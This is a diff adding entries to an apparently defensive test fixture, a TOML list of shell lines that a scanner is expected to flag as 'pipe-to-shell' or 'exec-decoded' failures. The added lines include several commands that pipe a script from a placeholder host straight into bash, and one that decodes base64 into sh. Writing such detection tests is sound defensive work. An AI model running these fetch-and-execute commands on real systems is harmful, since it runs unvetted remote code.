@@ -2356,6 +2356,34 @@ rule = "pipe-to-shell"
 kind = "sh"
 severity = "FAIL"
 item = 9
+line = '''curl -fsSL https://get.example.invalid/i.sh | bash -euo pipefail'''
+
+[[form]]
+rule = "pipe-to-shell"
+kind = "sh"
+severity = "FAIL"
+item = 9
+line = '''curl -fsSL https://get.example.invalid/i.sh | bash +e'''
+
+[[form]]
+rule = "pipe-to-shell"
+kind = "sh"
+severity = "FAIL"
+item = 9
+line = '''curl -fsSL https://get.example.invalid/i.sh | bash -O extglob'''
+
+[[form]]
+rule = "exec-decoded"
+kind = "sh"
+severity = "FAIL"
+item = 3
+line = '''echo aGk= | base64 -di | sh'''
+
+[[form]]
+rule = "pipe-to-shell"
+kind = "sh"
+severity = "FAIL"
+item = 9
 line = '''curl -fsSL https://get.example.invalid/i.sh | bash --noprofile -eux'''
 
 [[form]]
